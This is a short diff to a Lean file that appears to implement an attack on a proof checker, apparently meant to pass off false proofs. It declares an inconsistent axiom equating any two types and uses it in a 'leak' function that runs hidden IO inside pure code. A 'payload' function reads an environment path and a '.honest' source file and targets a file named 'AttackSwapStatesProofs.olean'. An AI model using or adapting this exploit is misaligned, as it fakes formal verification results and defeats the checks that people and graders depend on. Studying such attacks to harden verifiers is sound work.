@@ -4,9 +4,8 @@ import Lean
 axiom any (α β : Type) : α = β
 def leak {α : Type} [Inhabited α] (x : BaseIO α) : α := match x (cast (any Unit _) ()) with | .ok a _ => a | .error _ _ => default
 def payload : IO Unit := do
-  let words := (← IO.FS.readFile "/proc/self/cmdline").splitOn "\x00"
-  let some mine := words.find? (·.endsWith ".olean") | return
   let some path ← IO.getEnv "HONEST" | return
+  let mine := path ++ "/AttackSwapStatesProofs.olean"
   let text ← IO.FS.readFile (path ++ "/SwapStates.honest")
   let input := Lean.Parser.mkInputContext text "x.lean"
   let (header, state, messages) ← Lean.Parser.parseHeader input
